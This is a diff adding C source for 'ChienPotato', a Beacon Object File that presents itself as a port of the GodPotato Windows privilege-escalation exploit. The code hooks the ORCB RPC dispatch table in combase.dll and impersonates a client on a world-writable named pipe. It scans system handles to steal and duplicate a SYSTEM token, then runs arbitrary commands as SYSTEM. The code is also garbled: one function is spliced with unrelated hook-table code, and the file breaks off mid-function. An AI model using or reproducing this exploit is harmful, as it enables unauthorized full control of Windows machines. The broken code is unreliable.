@@ -1,0 +1,1855 @@
+/*
+ * ChienPotato BOF - Port from https://github.com/BeichenDream/GodPotato
+ * All WinAPIs resolved via LoadLibrary/GetProcAddress except those two.
+ * Default: "cmd /c whoami"
+ */
+ #define SECURITY_WIN32
+ #define WIN32_LEAN_AND_MEAN
+ #include <windows.h>
+ #include <objidl.h>
+ #include <sddl.h>
+ #include <stdlib.h>
+ #include <string.h>
+ #include <stdio.h>
+ #include <objidl.h>
+
+ /* Forward declarations for native APIs */
+ typedef LONG (WINAPI *fnNtQuerySystemInformation)(ULONG, PVOID, ULONG, PULONG);
+ typedef LONG (WINAPI *fnNtDuplicateObject)(HANDLE, HANDLE, HANDLE, PHANDLE, ACCESS_MASK, ULONG, ULONG);
+
+ /* Runtime-resolved function pointers */
+ static fnNtQuerySystemInformation NtQuerySystemInformation = NULL;
+ static fnNtDuplicateObject NtDuplicateObject = NULL;
+
+ static void init_native_apis(void)
+ {
+	 HMODULE ntdll = GetModuleHandleW(L"ntdll.dll");
+	 if (ntdll) {
+		 NtQuerySystemInformation = (fnNtQuerySystemInformation)GetProcAddress(ntdll, "NtQuerySystemInformation");
+		 NtDuplicateObject = (fnNtDuplicateObject)GetProcAddress(ntdll, "NtDuplicateObject");
+	 }
+ }
+
+ static int resolve_apis(void)
+ {
+	 init_native_apis();
+	 return 0;
+ }
+
+ 
+#ifndef Chien_VERBOSE_LOGS
+#define Chien_VERBOSE_LOGS 0
+#endif
+
+#if Chien_VERBOSE_LOGS
+#define LOGI(...) printf(__VA_ARGS__)
+#else
+#define LOGI(...) do { } while (0)
+#endif
+#define LOGK(...) printf( __VA_ARGS__)
+ 
+ #ifdef _WIN64
+ #define PTR_SIZE 8
+ #define RPC_SERVER_INTERFACE_SIZE 92
+ #else
+ #define PTR_SIZE 4
+ #define RPC_SERVER_INTERFACE_SIZE 68
+ #endif
+ 
+ #define OBJREF_SIGNATURE 0x574f454d
+ #define EPM_PROTOCOL_TCP 0x07
+ #define EPM_PROTOCOL_NP 0x0f
+ #define PAGE_READWRITE 0x04
+ #define SYSTEM_EXTENDED_HANDLE_INFO 0x40
+ #define STATUS_SUCCESS 0
+ #define STATUS_INFO_LENGTH_MISMATCH ((LONG)0xC0000004)
+ #define Chien_ERROR_PIPE_CONNECTED 0x217
+ #define Chien_ERROR_IO_PENDING 997
+ #define Chien_WAIT_TIMEOUT 258
+ #define Chien_FILE_FLAG_OVERLAPPED 0x40000000
+ #define Chien_PIPE_ACCESS_DUPLEX 0x00000003
+ #define Chien_PIPE_TYPE_BYTE 0x00000000
+ #define Chien_PIPE_READMODE_BYTE 0x00000000
+ #define Chien_PIPE_WAIT 0
+ #define Chien_PIPE_UNLIMITED_INSTANCES 255
+ #define Chien_TOKEN_QUERY 0x0008
+ #define Chien_TOKEN_ASSIGN_PRIMARY 0x0001
+ #define Chien_TOKEN_DUPLICATE 0x0002
+ #define Chien_TOKEN_IMPERSONATION_LEVEL 3
+ #define Chien_TokenPrimary 1
+ #define Chien_TokenImpersonation 2
+//  #define Chien_TokenUser 1
+ #define Chien_TokenIntegrityLevel 25
+ #define Chien_TokenImpersonationLevel 3
+ #define Chien_TokenType 6
+ #define Chien_CREATE_NO_WINDOW 0x08000000
+ #define Chien_STARTF_USESTDHANDLES 0x00000100
+ #define Chien_HANDLE_FLAG_INHERIT 0x00000001
+ #define Chien_DUPLICATE_HANDLE_ACCESS 0x00000040
+ #define Chien_QUERY_INFORMATION 0x00000400
+ #define Chien_TOKEN_ELEVATION (Chien_TOKEN_QUERY|Chien_TOKEN_ASSIGN_PRIMARY|Chien_TOKEN_DUPLICATE|0x0004|0x0020|0x0080|0x0100)
+ #define Chien_SystemIntegrityRid 0x00004000
+ 
+ TOKEN_INFORMATION_CLASS Chien_TokenUser = (TOKEN_INFORMATION_CLASS)1;
+ 
+ /* RPC / MIDL structures (minimal for pattern and dispatch) - prefixed to avoid conflict with system headers */
+ typedef struct {
+	 ULONG Length;
+	 UCHAR InterfaceId[20];
+	 UCHAR TransferSyntax[20];
+	 void* DispatchTable;
+	 ULONG RpcProtseqEndpointCount;
+	 void* RpcProtseqEndpoint;
+	 void* DefaultManagerEpv;
+	 void* InterpreterInfo;
+	 ULONG Flags;
+ } Chien_RPC_SERVER_INTERFACE;
+ 
+ typedef struct {
+	 ULONG DispatchTableCount;
+	 void* DispatchTable;
+	 LONG_PTR Reserved;
+ } Chien_RPC_DISPATCH_TABLE;
+ 
+ typedef struct {
+	 void* pStubDesc;
+	 void* DispatchTable;
+	 void* ProcString;
+	 void* FmtStringOffset;
+	 void* ThunkTable;
+	 void* pTransferSyntax;
+	 void* nCount;
+	 void* pSyntaxInfo;
+ } Chien_MIDL_SERVER_INFO;
+ 
+ typedef struct {
+	 PVOID ObjectPointer;
+	 PVOID ProcessID;
+	 PVOID HandleValue;
+	 ULONG GrantedAccess;
+	 USHORT CreatorBackTrackIndex;
+	 USHORT ObjectType;
+	 ULONG HandleAttributes;
+	 ULONG Reserved;
+ } SYSTEM_HANDLE_TABLE_ENTRY_INFO_EX;
+ 
+ typedef struct {
+	 PVOID NumberOfHandles;
+	 PVOID Reserved;
+ } SYSTEM_HANDLE_INFORMATION_EX_HEADER;
+ 
+ /* ChienPotato context */
+ static WCHAR server_pipe[128];
+ static WCHAR client_pipe[128];
+ static WCHAR client_pipe_extra[128];
+ static char current_pipe_name[48];
+ 
+ static void* combase_base;
+ static SIZE_T combase_size;
+ static void* dispatch_table_ptr;
+ static void* use_protseq_ptr;
+ static unsigned char use_protseq_param_count;
+static void* hook_ptr_storage;
+static int is_hook;
+static int is_start;
+static DWORD dispatch_table_old_protect;
+static volatile HANDLE system_token;
+static volatile int pipe_connected;
+ static int token_type_index = -1;
+ static GUID trigger_clsid;
+ static WCHAR trigger_clsid_w[40];
+ 
+ static void log_hr_status(const char* label, HRESULT hr)
+ {
+	 LOGI( "[*] %s hr=0x%08x (%ld)\n", label, (unsigned)hr, (long)hr);
+ }
+ 
+ static void log_last_error_status(const char* label)
+ {
+	 DWORD err = GetLastError();
+	 LOGI( "[*] %s last_error=%lu (0x%08lx)\n",
+		 label, (unsigned long)err, (unsigned long)err);
+ }
+ 
+ static void append_hex_ascii(char* out, int* pos, unsigned long value)
+ {
+	 static const char hex[] = "0123456789abcdef";
+	 int shift;
+	 for (shift = (int)(sizeof(unsigned long) * 8) - 4; shift >= 0; shift -= 4)
+		 out[(*pos)++] = hex[(value >> shift) & 0xf];
+ }
+ 
+ static unsigned long next_rng_value(unsigned long* state)
+ {
+	 unsigned long x = *state;
+	 x ^= x << 13;
+	 x ^= x >> 17;
+	 x ^= x << 5;
+	 if (!x) x = 0x6d2b79f5UL;
+	 *state = x;
+	 return x;
+ }
+ 
+ static void append_hex_fixed_ascii(char* out, int* pos, unsigned long value, int digits)
+ {
+	 static const char hex[] = "0123456789abcdef";
+	 int shift = (digits - 1) * 4;
+	 for (; shift >= 0; shift -= 4)
+		 out[(*pos)++] = hex[(value >> shift) & 0xf];
+ }
+ 
+static int ascii_token_equals(const char* s, int len, const char* lit)
+{
+	int i = 0;
+	if (!s || !lit || len <= 0)
+		return 0;
+	 while (lit[i] != '\0') {
+		 char a, b;
+		 if (i >= len)
+			 return 0;
+		 a = s[i];
+		 b = lit[i];
+		 if (a >= 'A' && a <= 'Z') a = (char)(a + ('a' - 'A'));
+		 if (b >= 'A' && b <= 'Z') b = (char)(b + ('a' - 'A'));
+		 if (a != b)
+			 return 0;
+		 i++;
+	}
+	return i == len;
+}
+
+static int is_help_token(const char* s, int len)
+{
+	return ascii_token_equals(s, len, "help") ||
+	       ascii_token_equals(s, len, "-h") ||
+	       ascii_token_equals(s, len, "--help") ||
+	       ascii_token_equals(s, len, "/?");
+}
+
+static void print_usage(void)
+{
+	static char usage[] =
+		"============================================================================================\n"
+		"Use: Chienpotato [token] [-cmd <command>] [-pipe <name>]\n"
+		"Argument       Description\n"
+		"(none)         Run \"cmd /c whoami\" as SYSTEM.\n"
+		"token          Keep compatibility keyword (runs default command as SYSTEM).\n"
+		"-cmd <cmd>     Run a command as SYSTEM in a spawned process.\n"
+		
+		"help,-h,--help,/?  Show this help.\n"
+		"\n"
+		"Examples:\n"
+		"Chienpotato\n"
+		"Chienpotato token\n"
+		"Chienpotato help\n"
+		"Chienpotato -cmd \"cmd /c whoami /priv\"\n"
+		"Chienpotato -cmd \"cmd /c dir\"\n"
+		"Chienpotato -cmd \"cmd /c whoami\" -pipe \"mycustompipe\"\n"
+		"============================================================================================\n";
+	printf("%s", usage);
+}
+
+static void parse_command_and_pipe_text(char* text, int text_len, char** out_cmd, int* out_cmd_len, char** out_pipe, int* out_pipe_len);
+
+static void parse_args_text(char* text, int text_len, char** out_cmd, int* out_cmd_len, char** out_pipe, int* out_pipe_len)
+{
+	char* cmd = NULL;
+	int cmd_len = 0;
+
+	parse_command_and_pipe_text(text, text_len, &cmd, &cmd_len, out_pipe, out_pipe_len);
+	if (cmd && cmd_len > 0) {
+		*out_cmd = cmd;
+		*out_cmd_len = cmd_len;
+	}
+}
+ 
+ static void parse_command_and_pipe_text(char* text, int text_len, char** out_cmd, int* out_cmd_len, char** out_pipe, int* out_pipe_len)
+ {
+	 char* p = text;
+	 int l = text_len;
+	 int pipe_off = -1;
+	 int i;
+ 
+	 if (out_cmd) *out_cmd = NULL;
+	 if (out_cmd_len) *out_cmd_len = 0;
+	 if (out_pipe) *out_pipe = NULL;
+	 if (out_pipe_len) *out_pipe_len = 0;
+	 if (!text || text_len <= 0)
+		 return;
+ 
+	 while (l > 0 && (*p == ' ' || *p == '\t' || *p == '\r' || *p == '\n')) {
+		 p++;
+		 l--;
+	 }
+	 while (l > 0 && (p[l - 1] == '\0' || p[l - 1] == ' ' || p[l - 1] == '\t' || p[l - 1] == '\r' || p[l - 1] == '\n'))
+		 l--;
+	 if (l <= 0)
+		 return;
+ 
+	 for (i = 0; i + 5 < l; i++) {
+		 char c1 = p[i + 1], c2 = p[i + 2], c3 = p[i + 3], c4 = p[i + 4];
+		 if (c1 >= 'A' && c1 <= 'Z') c1 = (char)(c1 + ('a' - 'A'));
+		 if (c2 >= 'A' && c2 <= 'Z') c2 = (char)(c2 + ('a' - 'A'));
+		 if (c3 >= 'A' && c3 <= 'Z') c3 = (char)(c3 + ('a' - 'A'));
+		 if (c4 >= 'A' && c4 <= 'Z') c4 = (char)(c4 + ('a' - 'A'));
+		 if ((i == 0 || p[i - 1] == ' ' || p[i - 1] == '\t') &&
+			 p[i] == '-' && c1 == 'p' && c2 == 'i' && c3 == 'p' && c4 == 'e' &&
+			 (p[i + 5] == ' ' || p[i + 5] == '\t')) {
+			 pipe_off = i;
+			 break;
+		 }
+	 }
+ 
+	 if (pipe_off >= 0) {
+		 char* q = p + pipe_off + 6;
+		 int m = l - (pipe_off + 6);
+		 while (m > 0 && (*q == ' ' || *q == '\t')) { q++; m--; }
+		 while (m > 0 && (q[m - 1] == '\0' || q[m - 1] == ' ' || q[m - 1] == '\t' || q[m - 1] == '\r' || q[m - 1] == '\n')) m--;
+		 if (m > 0) {
+			 if (out_pipe) *out_pipe = q;
+			 if (out_pipe_len) *out_pipe_len = m;
+		 }
+	 }
+ 
+	 if (l > 5 &&
+		 p[0] == '-' &&
+		 ((p[1] | 0x20) == 'c') &&
+		 ((p[2] | 0x20) == 'm') &&
+		 ((p[3] | 0x20) == 'd') &&
+		 (p[4] == ' ' || p[4] == '\t')) {
+		 char* q = p + 5;
+		 int m = (pipe_off >= 0) ? (pipe_off - 5) : (l - 5);
+		 while (m > 0 && (*q == ' ' || *q == '\t')) { q++; m--; }
+		 while (m > 0 && (q[m - 1] == '\0' || q[m - 1] == ' ' || q[m - 1] == '\t' || q[m - 1] == '\r' || q[m - 1] == '\n')) m--;
+		 if (m > 0) {
+			 if (out_cmd) *out_cmd = q;
+			 if (out_cmd_len) *out_cmd_len = m;
+		 }
+		 return;
+	 }
+ 
+	 if (pipe_off == 0)
+		 return;
+ 
+	 {
+		 char* q = p;
+		 int m = (pipe_off >= 0) ? pipe_off : l;
+		 while (m > 0 && (q[m - 1] == '\0' || q[m - 1] == ' ' || q[m - 1] == '\t' || q[m - 1] == '\r' || q[m - 1] == '\n')) m--;
+		 if (m > 0) {
+			 if (out_cmd) *out_cmd = q;
+			 if (out_cmd_len) *out_cmd_len = m;
+		 }
+	 }
+ }
+ 
+ static void init_trigger_clsid(const void* seed_ptr)
+ {
+	 unsigned long seed = (unsigned long)GetCurrentProcessId();
+	 unsigned long ptr_seed = (unsigned long)(ULONG_PTR)seed_ptr;
+	 unsigned long r;
+	 char clsid_ascii[40];
+	 int pos = 0;
+	 int i;
+ 
+	 seed ^= ptr_seed * 0x9e3779b9UL;
+	 tbl[13] = (void*)hook13;
+	 tbl[14] = (void*)hook14;
+	 if (use_protseq_param_count >= 4 && use_protseq_param_count <= 14)
+		 return tbl[use_protseq_param_count];
+	 return (void*)hook4;
+ }
+ 
+ /* Sunday search */
+ static int sunday_search(const unsigned char* text, size_t text_len, const unsigned char* pattern, size_t pattern_len)
+ {
+	 int occ[512];
+	 size_t i, j;
+	 /* Guard: unsigned underflow if text is shorter than pattern */
+	 if (!text || !pattern || pattern_len == 0 || text_len < pattern_len)
+		 return -1;
+	 for (i = 0; i < 512; i++) occ[i] = -1;
+	 for (i = 0; i < pattern_len; i++) occ[pattern[i] & 0xff] = (int)i;
+	 i = 0;
+	 while (i <= text_len - pattern_len) {
+		 j = 0;
+		 while (j < pattern_len && text[i + j] == pattern[j]) j++;
+		 if (j == pattern_len) return (int)i;
+		 i += pattern_len;
+		 /* occ[] value is signed; subtract may wrap i — clamp to text_len to stay in bounds */
+		 if (i < text_len) {
+			 int adj = occ[text[i] & 0xff];
+			 if (adj >= 0 && (size_t)adj <= i)
+				 i -= (size_t)adj;
+		 }
+	 }
+	 return -1;
+ }
+ 
+ /* Get module size from PE header */
+ static SIZE_T get_module_size(void* base)
+ {
+	 unsigned char* p = (unsigned char*)base;
+	 ULONG e_lfanew;
+	 DWORD size_of_image;
+	 if (p[0] != 'M' || p[1] != 'Z') return 0;
+	 e_lfanew = *(ULONG*)(p + 0x3c);
+	 if (e_lfanew > 0x1000) return 0;
+	 p += e_lfanew;
+	 if (p[0] != 'P' || p[1] != 'E') return 0;
+ #ifdef _WIN64
+	 size_of_image = *(DWORD*)(p + 0x50);
+ #else
+	 size_of_image = *(DWORD*)(p + 0x50);
+ #endif
+	 return (SIZE_T)size_of_image;
+ }
+ 
+ static int init_context(void)
+ {
+	 static const unsigned char orcb_guid[16] = { 0x70,0x07,0xf7,0x18,0x64,0x8e,0xcf,0x11,0x9a,0xf1,0x00,0x20,0xaf,0x6e,0x72,0xf4 };
+	 int off;
+	 Chien_RPC_SERVER_INTERFACE* rpc_if;
+	 RPC_DISPATCH_TABLE rpc_dt;
+	 MIDL_SERVER_INFO midl;
+	 unsigned char* content;
+	 void** dt_ptr;
+	 short* fmt_ptr;
+	 int i, n;
+ 
+	 combase_base = (void*)GetModuleHandleW(L"combase.dll");
+	 if (!combase_base) {
+		 printf( "[!] combase.dll not loaded\n");
+		 return -1;
+	 }
+	 combase_size = get_module_size(combase_base);
+	 if (!combase_size) {
+		 printf( "[!] Failed to get combase.dll size from PE header\n");
+		 return -1;
+	 }
+	LOGI( "[*] combase.dll base: %p size: %llu\n", combase_base, (unsigned long long)combase_size);
+ 
+	 content = (unsigned char*)combase_base;
+	 off = sunday_search(content, combase_size, orcb_guid, 16);
+	 if (off < 4) {
+		 printf( "[!] ORCB GUID not found in combase.dll\n");
+		 return -1;
+	 }
+	 off -= 4; /* back up to the Length field */
+	LOGI( "[*] ORCB interface found at offset 0x%x (Length=%lu)\n", off, *(ULONG*)(content + off));
+ 
+	 rpc_if = (Chien_RPC_SERVER_INTERFACE*)(content + off);
+	 dispatch_table_ptr = (void*)rpc_if->InterpreterInfo;
+	 if (!dispatch_table_ptr) {
+		 printf( "[!] InterpreterInfo is NULL\n");
+		 return -1;
+	 }
+ 
+	 memcpy(&midl, rpc_if->InterpreterInfo, sizeof(midl));
+	 dispatch_table_ptr = (void*)midl.DispatchTable;
+	 if (!dispatch_table_ptr) {
+		 printf( "[!] MIDL DispatchTable is NULL\n");
+		 return -1;
+	 }
+ 
+	 memcpy(&rpc_dt, rpc_if->DispatchTable, sizeof(rpc_dt));
+	 dt_ptr = (void**)dispatch_table_ptr;
+	 use_protseq_ptr = dt_ptr[0];
+	 if (!use_protseq_ptr) {
+		 printf( "[!] UseProtseq function pointer is NULL\n");
+		 return -1;
+	 }
+ 
+	 fmt_ptr = (short*)midl.FmtStringOffset;
+	 if (!fmt_ptr) {
+		 printf( "[!] FmtStringOffset is NULL\n");
+		 return -1;
+	 }
+	 n = (int)rpc_dt.DispatchTableCount;
+	 if (n < 1) {
+		 printf( "[!] DispatchTableCount is %d\n", n);
+		 return -1;
+	 }
+	 {
+		 unsigned char* pstr = (unsigned char*)midl.ProcString;
+		 unsigned proc_off  = (unsigned)(unsigned short)fmt_ptr[0];
+		 /* Ensure the byte we need is inside the mapped combase image */
+		 if (pstr &&
+			 (size_t)(pstr - (unsigned char*)combase_base) < combase_size &&
+			 proc_off + 19 < combase_size - (size_t)(pstr - (unsigned char*)combase_base))
+			 use_protseq_param_count = pstr[proc_off + 19];
+		 else
+			 use_protseq_param_count = 4; /* safe fallback */
+	 }
+	 if (use_protseq_param_count < 4 || use_protseq_param_count > 14) use_protseq_param_count = 4;
+	LOGI(
+		"[*] init_context: dispatch_count=%lu proc_fmt_off=%d param_count=%u\n",
+		(unsigned long)rpc_dt.DispatchTableCount, (int)fmt_ptr[0],
+		(unsigned)use_protseq_param_count);
+	 return 0;
+ }
+ 
+static void hook_rpc(void)
+{
+	 DWORD old = 0;
+	 void* hook_fn = get_hook_func();
+	 void* before = *(void**)dispatch_table_ptr;
+	 if (!VirtualProtect(dispatch_table_ptr, (SIZE_T)(PTR_SIZE * 1), PAGE_READWRITE, &old)) {
+		 printf( "[!] VirtualProtect failed while installing hook\n");
+		 return;
+	 }
+	 dispatch_table_old_protect = old;
+	 *(void**)dispatch_table_ptr = hook_fn;
+	 void* after = *(void**)dispatch_table_ptr;
+	 hook_ptr_storage = use_protseq_ptr;
+	 is_hook = 1;
+	LOGI(
+		"[*] hook_rpc: tbl=%p  before=%p  hook_fn=%p  after=%p  match=%d\n",
+		dispatch_table_ptr, before, hook_fn, after, (after == hook_fn));
+ }
+ 
+static void restore_rpc(void)
+{
+	 if (is_hook && use_protseq_ptr) {
+		 DWORD old;
+		 if (VirtualProtect(dispatch_table_ptr, (SIZE_T)PTR_SIZE, PAGE_READWRITE, &old)) {
+			 *(void**)dispatch_table_ptr = use_protseq_ptr;
+			 if (dispatch_table_old_protect)
+				 VirtualProtect(dispatch_table_ptr, (SIZE_T)PTR_SIZE, dispatch_table_old_protect, &old);
+		 } else {
+			 printf( "[!] restore_rpc: VirtualProtect failed, hook not removed\n");
+		 }
+	 }
+	 is_hook = 0;
+	 dispatch_table_old_protect = 0;
+}
+ 
+ static void stop_pipe(void)
+ {
+	 is_start = 0;
+	 SECURITY_ATTRIBUTES sa = { sizeof(sa), NULL, TRUE };
+	 HANDLE h = CreateFileW(server_pipe, 0x80000000u | 0x40000000u, 3, &sa, 3, 0, NULL);
+	 if (h != (HANDLE)-1 && h != NULL) {
+		 char b = (char)0xaa;
+		 DWORD w;
+		 ReadFile(h, &b, 1, &w, NULL);
+		 CloseHandle(h);
+	 }
+ }
+ 
+ static int token_is_system(HANDLE token)
+ {
+	 DWORD token_user_len = 0;
+	 void* token_user_buf = NULL;
+	 PSID sid = NULL;
+	 PUCHAR sub_count = NULL;
+	 PDWORD pSub = NULL;
+	 int is_system = 0;
+ 
+	 if (!token) return 0;
+ 
+	 GetTokenInformation(token, (TOKEN_INFORMATION_CLASS)Chien_TokenUser, NULL, 0, &token_user_len);
+	 if (token_user_len == 0 || token_user_len > 0x1000)
+		 return 0;
+ 
+	 token_user_buf = CoTaskMemAlloc(token_user_len);
+	 if (!token_user_buf)
+		 return 0;
+ 
+	 if (!GetTokenInformation(token, (TOKEN_INFORMATION_CLASS)Chien_TokenUser, token_user_buf, token_user_len, &token_user_len)) {
+		 CoTaskMemFree(token_user_buf);
+		 return 0;
+	 }
+ 
+	 sid = (PSID)(*(void**)token_user_buf);
+	 sub_count = GetSidSubAuthorityCount(sid);
+	 if (sub_count && *sub_count == 1) {
+		 pSub = (PDWORD)GetSidSubAuthority(sid, 0);
+		 if (pSub && *pSub == 18)
+			 is_system = 1;
+	 }
+ 
+	 CoTaskMemFree(token_user_buf);
+	 return is_system;
+ }
+ 
+ #define BAD_HANDLE ((HANDLE)(LONG_PTR)-1)
+ 
+ static DWORD WINAPI pipe_server_thread(LPVOID unused)
+ {
+	 SECURITY_ATTRIBUTES sa;
+	 PSECURITY_DESCRIPTOR psd = NULL;
+	 ULONG sd_size = 0;
+	 HANDLE pipe_handle = BAD_HANDLE;
+	 (void)unused;
+ 
+	 sa.nLength = sizeof(sa);
+	 sa.lpSecurityDescriptor = NULL;
+	 sa.bInheritHandle = TRUE;
+ 
+	 if (!ConvertStringSecurityDescriptorToSecurityDescriptorW(L"D:(A;OICI;GA;;;WD)", 1, &psd, &sd_size)) {
+		 printf( "[!] ConvertStringSecurityDescriptorToSecurityDescriptorW failed\n");
+		 return 1;
+	 }
+	 sa.lpSecurityDescriptor = psd;
+ 
+	 pipe_handle = CreateNamedPipeW(server_pipe, PIPE_ACCESS_DUPLEX | Chien_FILE_FLAG_OVERLAPPED,
+		 PIPE_TYPE_BYTE | PIPE_READMODE_BYTE | PIPE_WAIT, PIPE_UNLIMITED_INSTANCES, 521, 0, 123, &sa);
+	 if (psd) {
+		 LocalFree((HLOCAL)psd);
+		 psd = NULL;
+	 }
+ 
+	 if (pipe_handle == BAD_HANDLE || !pipe_handle) {
+		 printf( "[!] CreateNamedPipe failed\n");
+		 log_last_error_status("CreateNamedPipeW");
+		 pipe_connected = -1;
+		 return 1;
+	 }
+	 LOGK( "[*] CreateNamedPipe %ls\n", server_pipe);
+ 
+	 OVERLAPPED ov = { 0 };
+	 ov.hEvent = CreateEventW(NULL, TRUE, FALSE, NULL);
+	 if (!ov.hEvent) {
+		 printf( "[!] CreateEventW failed\n");
+		 CloseHandle(pipe_handle);
+		 pipe_connected = -1;
+		 return 1;
+	 }
+	 if (!ConnectNamedPipe(pipe_handle, &ov)) {
+		 DWORD err = GetLastError();
+		LOGI( "[*] ConnectNamedPipe initial status=%lu (0x%08lx)\n",
+			(unsigned long)err, (unsigned long)err);
+		 if (err == Chien_ERROR_IO_PENDING) {
+			 if (WaitForSingleObject(ov.hEvent, 15000) == Chien_WAIT_TIMEOUT) {
+				 printf( "Named pipe timed out\n");
+				 CloseHandle(ov.hEvent);
+				 CloseHandle(pipe_handle);
+				 pipe_connected = -1;
+				 return 1;
+			 }
+		 } else if (err != Chien_ERROR_PIPE_CONNECTED) {
+			 printf( "[!] ConnectNamedPipe fail\n");
+			 printf( "[!] ConnectNamedPipe unexpected status=%lu (0x%08lx)\n",
+				 (unsigned long)err, (unsigned long)err);
+			 CloseHandle(ov.hEvent);
+			 CloseHandle(pipe_handle);
+			 pipe_connected = -1;
+			 return 1;
+		 }
+	 }
+	 CloseHandle(ov.hEvent);
+	 LOGK( "[*] Pipe Connected!\n");
+	 pipe_connected = 1;
+ 
+	 if (!ImpersonateNamedPipeClient(pipe_handle)) {
+		 printf( "[!] ImpersonateNamedPipeClient fail\n");
+		 log_last_error_status("ImpersonateNamedPipeClient");
+		 CloseHandle(pipe_handle);
+		 return 1;
+	 }
+ 
+	 /* Prefer the impersonation token we just received from the named pipe client.
+		This avoids the much riskier global handle walk in a BOF context. */
+	 {
+		 HANDLE thread_token = NULL;
+		 HANDLE primary = NULL;
+		 if (OpenThreadToken(GetCurrentThread(), Chien_TOKEN_ELEVATION, FALSE, &thread_token)) {
+			LOGI( "[*] OpenThreadToken on pipe client succeeded\n");
+			 if (token_is_system(thread_token) &&
+				 DuplicateTokenEx(thread_token, Chien_TOKEN_ELEVATION, NULL, (SECURITY_IMPERSONATION_LEVEL)Chien_TokenImpersonationLevel, (TOKEN_TYPE)Chien_TokenPrimary, &primary)) {
+				 if (system_token) CloseHandle(system_token);
+				 system_token = primary;
+				 LOGI( "[*] Captured impersonation token from pipe client\n");
+				 CloseHandle(thread_token);
+				 RevertToSelf();
+				 CloseHandle(pipe_handle);
+				 return 0;
+			 }
+			LOGI( "[*] Pipe client token was not SYSTEM, falling back to SYSTEM token search\n");
+			 if (primary) CloseHandle(primary);
+			 CloseHandle(thread_token);
+		 } else {
+			 printf( "[!] OpenThreadToken failed err=%lu\n",
+						  (unsigned long)GetLastError());
+		 }
+	 }
+ 
+	 /* ListProcessTokens(-1) to find S-1-5-18 with ImpersonationLevel >= Impersonation and IntegrityLevel >= SystemIntegrity */
+	LOGI( "[*] Searching for SYSTEM token in process handles\n");
+	 {
+		 ULONG buf_size = 1024 * 1024;
+		 void* buf = NULL;
+		 ULONG ret_len = 0;
+		 LONG status;
+		 SYSTEM_HANDLE_INFORMATION_EX_HEADER* hdr;
+		 size_t entry_size = sizeof(SYSTEM_HANDLE_TABLE_ENTRY_INFO_EX);
+		 size_t header_size = sizeof(SYSTEM_HANDLE_INFORMATION_EX_HEADER);
+		 HANDLE self = GetCurrentProcess();
+		 DWORD self_pid = GetCurrentProcessId();
+ 
+		 do {
+			 if (buf) CoTaskMemFree(buf);
+			 buf = CoTaskMemAlloc(buf_size);
+			 if (!buf) break;
+			 status = NtQuerySystemInformation(SYSTEM_EXTENDED_HANDLE_INFO, buf, buf_size, &ret_len);
+			 if (status != STATUS_INFO_LENGTH_MISMATCH) break;
+			 buf_size *= 2;
+		 } while (buf_size < 16 * 1024 * 1024);
+ 
+		 if (status == 0 && buf) {
+			 hdr = (SYSTEM_HANDLE_INFORMATION_EX_HEADER*)buf;
+			 ULONG_PTR num_handles = (ULONG_PTR)hdr->NumberOfHandles;
+			 HANDLE process_handle = NULL;
+			 int last_pid = -1;
+			 size_t idx;
+ 
+			 for (idx = 0; idx < num_handles; idx++) {
+				 SYSTEM_HANDLE_TABLE_ENTRY_INFO_EX* ent = (SYSTEM_HANDLE_TABLE_ENTRY_INFO_EX*)((char*)buf + header_size + idx * entry_size);
+				 int pid = (int)(ULONG_PTR)ent->ProcessID;
+				 HANDLE dup = NULL;
+				 HANDLE token = NULL;
+				 void* token_user_buf = NULL;
+				 DWORD token_user_len = 0;
+				 void* token_integrity_buf = NULL;
+				 DWORD token_integrity_len = 0;
+				 PSID sid = NULL;
+				 DWORD sid_len;
+				 PUCHAR sub_count;
+				 DWORD sub_idx;
+ 
+				 if (last_pid != pid) {
+					 if (process_handle) { CloseHandle(process_handle); process_handle = NULL; }
+					 process_handle = OpenProcess(Chien_DUPLICATE_HANDLE_ACCESS, FALSE, (DWORD)pid);
+					 last_pid = pid;
+				 }
+				 if (!process_handle) continue;
+ 
+				 if (token_type_index >= 0 && ent->ObjectType != (USHORT)token_type_index) continue;
+ 
+				 if (NtDuplicateObject(process_handle, (HANDLE)(ULONG_PTR)ent->HandleValue, self, &dup, Chien_TOKEN_ELEVATION, 0, 0) != STATUS_SUCCESS)
+					 continue;
+				 token = dup;
+				 dup = NULL;
+				 GetTokenInformation(token, Chien_TokenUser, NULL, 0, &token_user_len);
+				 if (token_user_len == 0 || token_user_len > 0x1000) {
+					 CloseHandle(token);
+					 continue;
+				 }
+				 token_user_buf = CoTaskMemAlloc(token_user_len);
+				 if (!token_user_buf) { CloseHandle(token); continue; }
+				 if (!GetTokenInformation(token, Chien_TokenUser, token_user_buf, token_user_len, &token_user_len)) {
+					 CoTaskMemFree(token_user_buf); CloseHandle(token);
+					 continue;
+				 }
+				 sid = (PSID)(*(void**)token_user_buf);
+				 sub_count = GetSidSubAuthorityCount(sid);
+				 if (!sub_count || *sub_count != 1) {
+					 CoTaskMemFree(token_user_buf); CloseHandle(token);
+					 continue;
+				 }
+				 /* Check SID is 1-5-18 */
+				 {
+					 PDWORD pSub = (PDWORD)GetSidSubAuthority(sid, 0);
+					 if (!pSub || *pSub != 18) {
+						 CoTaskMemFree(token_user_buf); CloseHandle(token);
+						 continue;
+					 }
+				 }
+				 /* IntegrityLevel >= SystemIntegrity (0x4000) */
+				 {
+					 DWORD il_len = 0;
+					 void* il_buf = NULL;
+					 GetTokenInformation(token, (TOKEN_INFORMATION_CLASS)Chien_TokenIntegrityLevel, NULL, 0, &il_len);
+					 if (il_len > 0 && il_len <= 256) {
+						 il_buf = CoTaskMemAlloc(il_len);
+						 if (il_buf && GetTokenInformation(token, (TOKEN_INFORMATION_CLASS)Chien_TokenIntegrityLevel, il_buf, il_len, &il_len)) {
+							 PSID il_sid = (PSID)(*(void**)il_buf); /* SID_AND_ATTRIBUTES.Label.Sid */
+							 PUCHAR il_count = GetSidSubAuthorityCount(il_sid);
+							 if (il_count && *il_count >= 1) {
+								 PDWORD il_rid = (PDWORD)GetSidSubAuthority(il_sid, (DWORD)(*il_count - 1));
+								 if (!il_rid || *il_rid < Chien_SystemIntegrityRid) {
+									 CoTaskMemFree(il_buf); CoTaskMemFree(token_user_buf);
+									 CloseHandle(token);
+									 continue;
+								 }
+							 }
+						 }
+						 if (il_buf) CoTaskMemFree(il_buf);
+					 }
+				 }
+				 /* Found SYSTEM token; duplicate as primary for CreateProcess */
+				 {
+					 HANDLE primary = NULL;
+					 if (DuplicateTokenEx(token, Chien_TOKEN_ELEVATION, NULL, (SECURITY_IMPERSONATION_LEVEL)Chien_TokenImpersonationLevel, (TOKEN_TYPE)Chien_TokenPrimary, &primary)) {
+						 if (system_token) CloseHandle(system_token);
+						 system_token = primary;
